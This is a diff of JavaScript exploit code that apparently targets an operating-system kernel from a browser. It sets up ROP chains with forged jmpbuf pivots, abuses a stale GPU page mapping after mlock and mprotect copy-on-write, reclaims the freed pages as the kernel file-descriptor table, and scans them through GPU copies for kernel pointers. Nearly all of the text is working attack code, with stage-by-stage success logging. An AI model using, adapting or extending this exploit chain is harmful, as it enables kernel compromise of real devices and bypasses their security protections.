-    p12_setup_gpu_copy(p12v_va + 0xb8000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-    p12_setup_gpu_copy(p12v_va + 0xbc000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
 
     // mlock user-wiring, then mprotect CPU write (COW unwires old pages,
     // GPU protection bits stay 0x10 so GPU PTE is not refreshed).
-    p12_frame(203, p12v_va, 0xc0000, 0);
+    p12_frame(203, p12v_va, P12FD_VICTIM_SIZE, 0);
     seed_result(RESULT_OFF);
     seed_result(SIGFAIL_OFF);
     setupSigCall(SIGRET_NO, stage.backing + UC_OFF);
@@ -2618,7 +2696,7 @@ return;
       return;
     }
 
-    p12_frame(74, p12v_va, 0xc0000, 0x13);
+    p12_frame(74, p12v_va, P12FD_VICTIM_SIZE, 0x13);
     seed_result(RESULT_OFF);
     seed_result(SIGFAIL_OFF);
     setupSigCall(SIGRET_NO, stage.backing + UC_OFF);
@@ -2631,6 +2709,26 @@ return;
       verdict('P12V_MPROTECT_FAIL|res=0x' + hex32(p12vMpH) + hex32(p12vMpL), 'fail');
       return;
     }
+
+    p12_frame(203, p12fdV2_va, P12FD_VICTIM_SIZE, 0);
+    seed_result(RESULT_OFF);
+    seed_result(SIGFAIL_OFF);
+    setupSigCall(SIGRET_NO, stage.backing + UC_OFF);
+    probePreWait('p12vB-mlock');
+    triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    const p12vBMlL = stage_view.getUint32(RESULT_OFF, true), p12vBMlH = stage_view.getUint32(RESULT_OFF + 4, true);
+    probePost('p12vB-mlock', `res=0x${hex32(p12vBMlH)}${hex32(p12vBMlL)}`);
+    if (p12vBMlL !== 0 || p12vBMlH !== 0) { verdict('P12VB_MLOCK_FAIL|res=0x' + hex32(p12vBMlH) + hex32(p12vBMlL), 'fail'); return; }
+
+    p12_frame(74, p12fdV2_va, P12FD_VICTIM_SIZE, 0x13);
+    seed_result(RESULT_OFF);
+    seed_result(SIGFAIL_OFF);
+    setupSigCall(SIGRET_NO, stage.backing + UC_OFF);
+    probePreWait('p12vB-mprotect-cow');
+    triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    const p12vBMpL = stage_view.getUint32(RESULT_OFF, true), p12vBMpH = stage_view.getUint32(RESULT_OFF + 4, true);
+    probePost('p12vB-mprotect-cow', `res=0x${hex32(p12vBMpH)}${hex32(p12vBMpL)}`);
+    if (p12vBMpL !== 0 || p12vBMpH !== 0) { verdict('P12VB_MPROTECT_FAIL|res=0x' + hex32(p12vBMpH) + hex32(p12vBMpL), 'fail'); return; }
 
     // ==== Session 100: fd-table reclaim of stale GPU victim via 2048-entry grow ====
     const P12FD_CHAIN = p12_map_off + 0x4000;
@@ -2680,13 +2778,20 @@ return;
     forgeJmpbufAt(JMPBUF_ROP, targets.pop_rax, stage.backing + P12FD_CHAIN);
     triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
     const p12fdG3L = stage_view.getUint32(RESULT_OFF, true), p12fdG3H = stage_view.getUint32(RESULT_OFF + 4, true);
-    // Free all 48 victim pages, then one dup allocates the active 4096-entry table immediately.
+    // Free both 256-page donors (512 pages), then one dup allocates the
+    // active fd table immediately out of the freshly freed pages.
     p12fdPos = P12FD_CHAIN;
     p12fdPush(targets.pop_rax); p12fdPush(480);
     p12fdPush(targets.pop_rdi); p12fdPush(p12v_fd);
     p12fdPush(targets.pop_rsi); p12fdPush(0);
     p12fdPush(trampoline);
     p12fdPush(targets.pop_rdi); p12fdPush(stage.backing + RESULT_OFF + 0x20);
+    p12fdPush(targets.store_rax);
+    p12fdPush(targets.pop_rax); p12fdPush(480);
+    p12fdPush(targets.pop_rdi); p12fdPush(p12fdV2_fd);
+    p12fdPush(targets.pop_rsi); p12fdPush(0);
+    p12fdPush(trampoline);
+    p12fdPush(targets.pop_rdi); p12fdPush(stage.backing + RESULT_OFF + 0x30);
     p12fdPush(targets.store_rax);
     p12fdPush(targets.pop_rax); p12fdPush(41);
     p12fdPush(targets.pop_rdi); p12fdPush(p12_shm_fd);
@@ -2698,24 +2803,30 @@ return;
     p12fdPush(trampoline);
     p12fdPush(targets.pop_rdi); p12fdPush(stage.backing + RESULT_OFF + 0x28);
     p12fdPush(targets.store_rax);
+    p12fdPush(targets.pop_rax); p12fdPush(6);
+    p12fdPush(targets.pop_rdi); p12fdPush(p12fdV2_fd);
+    p12fdPush(trampoline);
+    p12fdPush(targets.pop_rdi); p12fdPush(stage.backing + RESULT_OFF + 0x38);
+    p12fdPush(targets.store_rax);
     p12fdPush(targets.pop_rdi); p12fdPush(stage.backing + JMPBUF_ORIG);
     p12fdPush(targets.ret); p12fdPush(targets.longjmp_fn);
     forgeJmpbufAt(JMPBUF_ROP, targets.pop_rax, stage.backing + P12FD_CHAIN);
     triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
     const p12fdFtBL = stage_view.getUint32(RESULT_OFF + 0x20, true), p12fdFtBH = stage_view.getUint32(RESULT_OFF + 0x24, true);
+    const p12fdFtB2L = stage_view.getUint32(RESULT_OFF + 0x30, true), p12fdFtB2H = stage_view.getUint32(RESULT_OFF + 0x34, true);
     const p12fdClL = stage_view.getUint32(RESULT_OFF + 0x28, true), p12fdClH = stage_view.getUint32(RESULT_OFF + 0x2c, true);
     const p12fdLastBL = stage_view.getUint32(RESULT_OFF, true), p12fdLastBH = stage_view.getUint32(RESULT_OFF + 4, true);
-    probePost('p12fd-free-reclaim', `g1=0x${hex32(p12fdG1H)}${hex32(p12fdG1L)}|g2=0x${hex32(p12fdG2H)}${hex32(p12fdG2L)}|g3=0x${hex32(p12fdG3H)}${hex32(p12fdG3L)}|ftB=0x${hex32(p12fdFtBH)}${hex32(p12fdFtBL)}|lastB=0x${hex32(p12fdLastBH)}${hex32(p12fdLastBL)}|clB=0x${hex32(p12fdClH)}${hex32(p12fdClL)}`);
+    probePost('p12fd-free-reclaim', `g1=0x${hex32(p12fdG1H)}${hex32(p12fdG1L)}|g2=0x${hex32(p12fdG2H)}${hex32(p12fdG2L)}|g3=0x${hex32(p12fdG3H)}${hex32(p12fdG3L)}|ftB=0x${hex32(p12fdFtBH)}${hex32(p12fdFtBL)}|ftB2=0x${hex32(p12fdFtB2H)}${hex32(p12fdFtB2L)}|lastB=0x${hex32(p12fdLastBH)}${hex32(p12fdLastBL)}|clB=0x${hex32(p12fdClH)}${hex32(p12fdClL)}`);
 
     const P12FD_PAY0 = 0x20007ffffffffffn;
     const P12FD_PAY1 = 0x4000000001fffffn;
-    const p12fdScan = () => {
+    const p12fdScanPage = (base) => {
       let nz = 0, ptrs = 0, pays = 0, sample = '';
       let sampleOff = -1, sampleQ0 = 0n;
       for (let off = 0; off + 0x18 <= 0x1000; off += 8) {
-        const q0 = p12fdU64(p12_dst_off + off);
-        const q8 = p12fdU64(p12_dst_off + off + 8);
-        const q10 = p12fdU64(p12_dst_off + off + 0x10);
+        const q0 = p12fdU64(base + off);
+        const q8 = p12fdU64(base + off + 8);
+        const q10 = p12fdU64(base + off + 0x10);
         if (q0 !== 0n || q8 !== 0n || q10 !== 0n) nz++;
         if (q8 === P12FD_PAY0 && q10 === P12FD_PAY1) {
           pays++;
@@ -2726,140 +2837,1955 @@ return;
         }
         if (q0 >= 0xffff800000000000n && q0 < 0xffffffffffffffffn) ptrs++;
       }
-      const qoff0 = p12fdU64(p12_dst_off);
-      const qoff8 = p12fdU64(p12_dst_off + 8);
+      const qoff0 = p12fdU64(base);
+      const qoff8 = p12fdU64(base + 8);
       return { nz, ptrs, pays, sample, qoff8, qoff0, sampleOff, sampleQ0 };
     };
-    const p12fdScanLog = (label) => {
-      const s = p12fdScan();
-      probePost(label, `nz=0x${s.nz.toString(16)}|ptrs=0x${s.ptrs.toString(16)}|pays=0x${s.pays.toString(16)}|q8=0x${s.qoff8.toString(16)}|sample=${s.sample || '-'}`);
-      return s;
-    };
-    stage_write64(stage_view, p12_dst_off, 0xDEADBEEFCAFEBABEn);
-    p12_setup_gpu_copy(p12v_va, 0x1000);
-    probePreWait('p12fd-gpu0'); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-    const p12fdIo0H = stage_view.getUint32(RESULT_OFF + 4, true), p12fdIo0L = stage_view.getUint32(RESULT_OFF, true);
-    probePost('p12fd-gpu0', `io=0x${hex32(p12fdIo0H)}${hex32(p12fdIo0L)}`);
-    if (p12fdIo0L !== 0 || p12fdIo0H !== 0) { verdict('P12FD_GPU_READ_FAIL|chunk=0|io=0x' + hex32(p12fdIo0H) + hex32(p12fdIo0L), 'fail'); return; }
-    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-    const p12fdSc0 = p12fdScan();
-    probePost('p12fd-scan0', `nz=0x${p12fdSc0.nz.toString(16)}|ptrs=0x${p12fdSc0.ptrs.toString(16)}|pays=0x${p12fdSc0.pays.toString(16)}|sample=${p12fdSc0.sample || '-'}`);
 
-    stage_write64(stage_view, p12_dst_off, 0xDEADBEEFCAFEBABEn);
-    p12_setup_gpu_copy(p12v_va + 0x1000, 0x1000);
-    probePreWait('p12fd-gpu1'); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-    const p12fdIo1H = stage_view.getUint32(RESULT_OFF + 4, true), p12fdIo1L = stage_view.getUint32(RESULT_OFF, true);
-    probePost('p12fd-gpu1', `io=0x${hex32(p12fdIo1H)}${hex32(p12fdIo1L)}`);
-    if (p12fdIo1L !== 0 || p12fdIo1H !== 0) { verdict('P12FD_GPU_READ_FAIL|chunk=1|io=0x' + hex32(p12fdIo1H) + hex32(p12fdIo1L), 'fail'); return; }
+    // Batched GPU scan: first 4 KiB of all 512 donor pages -> scan shm.
+    for (let i = 0; i < P12FD_PAGES; i++) p12fdWriteCopyCmdAt(p12fdCmdOff + i * 0x1c, p12v_va + i * 0x4000, P12FD_SCAN_VA + i * 0x1000, 0x1000);
+    p12fdSubmitBatch(p12fdCmdOff, P12FD_PAGES);
+    probePreWait('p12fd-scan-b0'); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    const p12sio0L = stage_view.getUint32(RESULT_OFF, true), p12sio0H = stage_view.getUint32(RESULT_OFF + 4, true);
+    probePost('p12fd-scan-b0', `io=0x${hex32(p12sio0H)}${hex32(p12sio0L)}`);
+    if (p12sio0L !== 0 || p12sio0H !== 0) { verdict('P12FD_GPU_READ_FAIL|batch=0|io=0x' + hex32(p12sio0H) + hex32(p12sio0L), 'fail'); return; }
     p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-    const p12fdSc1 = p12fdScan();
-    probePost('p12fd-scan1', `nz=0x${p12fdSc1.nz.toString(16)}|ptrs=0x${p12fdSc1.ptrs.toString(16)}|pays=0x${p12fdSc1.pays.toString(16)}|sample=${p12fdSc1.sample || '-'}`);
+    for (let i = 0; i < P12FD_PAGES; i++) p12fdWriteCopyCmdAt(p12fdCmdOff + i * 0x1c, p12fdV2_va + i * 0x4000, P12FD_SCAN_VA + (P12FD_PAGES + i) * 0x1000, 0x1000);
+    p12fdSubmitBatch(p12fdCmdOff, P12FD_PAGES);
+    probePreWait('p12fd-scan-b1'); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    const p12sio1L = stage_view.getUint32(RESULT_OFF, true), p12sio1H = stage_view.getUint32(RESULT_OFF + 4, true);
+    probePost('p12fd-scan-b1', `io=0x${hex32(p12sio1H)}${hex32(p12sio1L)}`);
+    if (p12sio1L !== 0 || p12sio1H !== 0) { verdict('P12FD_GPU_READ_FAIL|batch=1|io=0x' + hex32(p12sio1H) + hex32(p12sio1L), 'fail'); return; }
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
 
-    stage_write64(stage_view, p12_dst_off, 0xDEADBEEFCAFEBABEn);
-    p12_setup_gpu_copy(p12v_va + 0x2000, 0x1000);
-    probePreWait('p12fd-gpu2'); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-    const p12fdIo2H = stage_view.getUint32(RESULT_OFF + 4, true), p12fdIo2L = stage_view.getUint32(RESULT_OFF, true);
-    probePost('p12fd-gpu2', `io=0x${hex32(p12fdIo2H)}${hex32(p12fdIo2L)}`);
-    if (p12fdIo2L !== 0 || p12fdIo2H !== 0) { verdict('P12FD_GPU_READ_FAIL|chunk=2|io=0x' + hex32(p12fdIo2H) + hex32(p12fdIo2L), 'fail'); return; }
-    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-    const p12fdSc2 = p12fdScan();
-    probePost('p12fd-scan2', `nz=0x${p12fdSc2.nz.toString(16)}|ptrs=0x${p12fdSc2.ptrs.toString(16)}|pays=0x${p12fdSc2.pays.toString(16)}|sample=${p12fdSc2.sample || '-'}`);
-
-    stage_write64(stage_view, p12_dst_off, 0xDEADBEEFCAFEBABEn);
-    p12_setup_gpu_copy(p12v_va + 0x3000, 0x1000);
-    probePreWait('p12fd-gpu3'); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-    const p12fdIo3HH = stage_view.getUint32(RESULT_OFF + 4, true), p12fdIo3LL = stage_view.getUint32(RESULT_OFF, true);
-    probePost('p12fd-gpu3', `io=0x${hex32(p12fdIo3HH)}${hex32(p12fdIo3LL)}`);
-    if (p12fdIo3LL !== 0 || p12fdIo3HH !== 0) { verdict('P12FD_GPU_READ_FAIL|chunk=3|io=0x' + hex32(p12fdIo3HH) + hex32(p12fdIo3LL), 'fail'); return; }
-    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-    const p12fdSc3 = p12fdScan();
-    probePost('p12fd-scan3', `nz=0x${p12fdSc3.nz.toString(16)}|ptrs=0x${p12fdSc3.ptrs.toString(16)}|pays=0x${p12fdSc3.pays.toString(16)}|sample=${p12fdSc3.sample || '-'}`);
-
-    // After growth past fd 2048 the old 2048-entry table is retired and its
-    // tail page contains freetable.ft_table (direct-map pointer to table base).
-    stage_write64(stage_view, p12_dst_off, 0xDEADBEEFCAFEBABEn);
-    p12_setup_gpu_copy(p12v_va + 0x4000, 0x1000);
-    triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-    const p12fdPg1 = p12fdScanLog('p12fd-pg1');
-    stage_write64(stage_view, p12_dst_off, 0xDEADBEEFCAFEBABEn);
-    p12_setup_gpu_copy(p12v_va + 0x8000, 0x1000);
-    triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-    const p12fdPg2 = p12fdScanLog('p12fd-pg2');
-    stage_write64(stage_view, p12_dst_off, 0xDEADBEEFCAFEBABEn);
-    p12_setup_gpu_copy(p12v_va + 0xc000, 0x1000);
-    triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-    const p12fdPg3 = p12fdScanLog('p12fd-pg3');
-    stage_write64(stage_view, p12_dst_off, 0xDEADBEEFCAFEBABEn);
-    p12_setup_gpu_copy(p12v_va + 0x10000, 0x1000);
-    triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-    const p12fdPg4 = p12fdScanLog('p12fd-pg4');
-    stage_write64(stage_view, p12_dst_off, 0xDEADBEEFCAFEBABEn);
-    p12_setup_gpu_copy(p12v_va + 0x14000, 0x1000);
-    triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-    const p12fdPg5 = p12fdScanLog('p12fd-pg5');
-    stage_write64(stage_view, p12_dst_off, 0xDEADBEEFCAFEBABEn);
-    p12_setup_gpu_copy(p12v_va + 0x18000, 0x1000);
-    triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-    const p12fdPg6 = p12fdScanLog('p12fd-pg6');
-    stage_write64(stage_view, p12_dst_off, 0xDEADBEEFCAFEBABEn);
-    p12_setup_gpu_copy(p12v_va + 0x1c000, 0x1000);
-    triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-    const p12fdPg7 = p12fdScanLog('p12fd-pg7');
-    stage_write64(stage_view, p12_dst_off, 0xDEADBEEFCAFEBABEn); p12_setup_gpu_copy(p12v_va + 0x20000, 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); const p12fdPg8 = p12fdScanLog('p12fd-pg8');
-    stage_write64(stage_view, p12_dst_off, 0xDEADBEEFCAFEBABEn); p12_setup_gpu_copy(p12v_va + 0x24000, 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); const p12fdPg9 = p12fdScanLog('p12fd-pg9');
-    stage_write64(stage_view, p12_dst_off, 0xDEADBEEFCAFEBABEn); p12_setup_gpu_copy(p12v_va + 0x28000, 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); const p12fdPg10 = p12fdScanLog('p12fd-pg10');
-    stage_write64(stage_view, p12_dst_off, 0xDEADBEEFCAFEBABEn); p12_setup_gpu_copy(p12v_va + 0x2c000, 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); const p12fdPg11 = p12fdScanLog('p12fd-pg11');
-    stage_write64(stage_view, p12_dst_off, 0xDEADBEEFCAFEBABEn); p12_setup_gpu_copy(p12v_va + 0x30000, 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); const p12fdPg12 = p12fdScanLog('p12fd-pg12');
-    stage_write64(stage_view, p12_dst_off, 0xDEADBEEFCAFEBABEn); p12_setup_gpu_copy(p12v_va + 0x34000, 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); const p12fdPg13 = p12fdScanLog('p12fd-pg13');
-    stage_write64(stage_view, p12_dst_off, 0xDEADBEEFCAFEBABEn); p12_setup_gpu_copy(p12v_va + 0x38000, 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); const p12fdPg14 = p12fdScanLog('p12fd-pg14');
-    stage_write64(stage_view, p12_dst_off, 0xDEADBEEFCAFEBABEn); p12_setup_gpu_copy(p12v_va + 0x3c000, 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); const p12fdPg15 = p12fdScanLog('p12fd-pg15');
-    stage_write64(stage_view, p12_dst_off, 0xDEADBEEFCAFEBABEn); p12_setup_gpu_copy(p12v_va + 0x40000, 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); const p12fdPg16 = p12fdScanLog('p12fd-pg16');
-    stage_write64(stage_view, p12_dst_off, 0xDEADBEEFCAFEBABEn); p12_setup_gpu_copy(p12v_va + 0x44000, 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); const p12fdPg17 = p12fdScanLog('p12fd-pg17');
-    stage_write64(stage_view, p12_dst_off, 0xDEADBEEFCAFEBABEn); p12_setup_gpu_copy(p12v_va + 0x48000, 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); const p12fdPg18 = p12fdScanLog('p12fd-pg18');
-    stage_write64(stage_view, p12_dst_off, 0xDEADBEEFCAFEBABEn); p12_setup_gpu_copy(p12v_va + 0x4c000, 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); const p12fdPg19 = p12fdScanLog('p12fd-pg19');
-    stage_write64(stage_view, p12_dst_off, 0xDEADBEEFCAFEBABEn); p12_setup_gpu_copy(p12v_va + 0x50000, 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); const p12fdPg20 = p12fdScanLog('p12fd-pg20');
-    stage_write64(stage_view, p12_dst_off, 0xDEADBEEFCAFEBABEn); p12_setup_gpu_copy(p12v_va + 0x54000, 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); const p12fdPg21 = p12fdScanLog('p12fd-pg21');
-    stage_write64(stage_view, p12_dst_off, 0xDEADBEEFCAFEBABEn); p12_setup_gpu_copy(p12v_va + 0x58000, 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); const p12fdPg22 = p12fdScanLog('p12fd-pg22');
-    stage_write64(stage_view, p12_dst_off, 0xDEADBEEFCAFEBABEn); p12_setup_gpu_copy(p12v_va + 0x5c000, 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); const p12fdPg23 = p12fdScanLog('p12fd-pg23');
-    stage_write64(stage_view, p12_dst_off, 0xDEADBEEFCAFEBABEn); p12_setup_gpu_copy(p12v_va + 0x60000, 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); const p12fdPg24 = p12fdScanLog('p12fd-pg24');
-    stage_write64(stage_view, p12_dst_off, 0xDEADBEEFCAFEBABEn); p12_setup_gpu_copy(p12v_va + 0x64000, 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); const p12fdPg25 = p12fdScanLog('p12fd-pg25');
-    stage_write64(stage_view, p12_dst_off, 0xDEADBEEFCAFEBABEn); p12_setup_gpu_copy(p12v_va + 0x68000, 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); const p12fdPg26 = p12fdScanLog('p12fd-pg26');
-    stage_write64(stage_view, p12_dst_off, 0xDEADBEEFCAFEBABEn); p12_setup_gpu_copy(p12v_va + 0x6c000, 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); const p12fdPg27 = p12fdScanLog('p12fd-pg27');
-    stage_write64(stage_view, p12_dst_off, 0xDEADBEEFCAFEBABEn); p12_setup_gpu_copy(p12v_va + 0x70000, 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); const p12fdPg28 = p12fdScanLog('p12fd-pg28');
-    stage_write64(stage_view, p12_dst_off, 0xDEADBEEFCAFEBABEn); p12_setup_gpu_copy(p12v_va + 0x74000, 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); const p12fdPg29 = p12fdScanLog('p12fd-pg29');
-    stage_write64(stage_view, p12_dst_off, 0xDEADBEEFCAFEBABEn); p12_setup_gpu_copy(p12v_va + 0x78000, 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); const p12fdPg30 = p12fdScanLog('p12fd-pg30');
-    stage_write64(stage_view, p12_dst_off, 0xDEADBEEFCAFEBABEn); p12_setup_gpu_copy(p12v_va + 0x7c000, 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); const p12fdPg31 = p12fdScanLog('p12fd-pg31');
-    stage_write64(stage_view, p12_dst_off, 0xDEADBEEFCAFEBABEn); p12_setup_gpu_copy(p12v_va + 0x80000, 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); const p12fdPg32 = p12fdScanLog('p12fd-pg32');
-    stage_write64(stage_view, p12_dst_off, 0xDEADBEEFCAFEBABEn); p12_setup_gpu_copy(p12v_va + 0x84000, 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); const p12fdPg33 = p12fdScanLog('p12fd-pg33');
-    stage_write64(stage_view, p12_dst_off, 0xDEADBEEFCAFEBABEn); p12_setup_gpu_copy(p12v_va + 0x88000, 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); const p12fdPg34 = p12fdScanLog('p12fd-pg34');
-    stage_write64(stage_view, p12_dst_off, 0xDEADBEEFCAFEBABEn); p12_setup_gpu_copy(p12v_va + 0x8c000, 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); const p12fdPg35 = p12fdScanLog('p12fd-pg35');
-    stage_write64(stage_view, p12_dst_off, 0xDEADBEEFCAFEBABEn); p12_setup_gpu_copy(p12v_va + 0x90000, 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); const p12fdPg36 = p12fdScanLog('p12fd-pg36');
-    stage_write64(stage_view, p12_dst_off, 0xDEADBEEFCAFEBABEn); p12_setup_gpu_copy(p12v_va + 0x94000, 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); const p12fdPg37 = p12fdScanLog('p12fd-pg37');
-    stage_write64(stage_view, p12_dst_off, 0xDEADBEEFCAFEBABEn); p12_setup_gpu_copy(p12v_va + 0x98000, 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); const p12fdPg38 = p12fdScanLog('p12fd-pg38');
-    stage_write64(stage_view, p12_dst_off, 0xDEADBEEFCAFEBABEn); p12_setup_gpu_copy(p12v_va + 0x9c000, 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); const p12fdPg39 = p12fdScanLog('p12fd-pg39');
-    stage_write64(stage_view, p12_dst_off, 0xDEADBEEFCAFEBABEn); p12_setup_gpu_copy(p12v_va + 0xa0000, 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); const p12fdPg40 = p12fdScanLog('p12fd-pg40');
-    stage_write64(stage_view, p12_dst_off, 0xDEADBEEFCAFEBABEn); p12_setup_gpu_copy(p12v_va + 0xa4000, 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); const p12fdPg41 = p12fdScanLog('p12fd-pg41');
-    stage_write64(stage_view, p12_dst_off, 0xDEADBEEFCAFEBABEn); p12_setup_gpu_copy(p12v_va + 0xa8000, 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); const p12fdPg42 = p12fdScanLog('p12fd-pg42');
-    stage_write64(stage_view, p12_dst_off, 0xDEADBEEFCAFEBABEn); p12_setup_gpu_copy(p12v_va + 0xac000, 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); const p12fdPg43 = p12fdScanLog('p12fd-pg43');
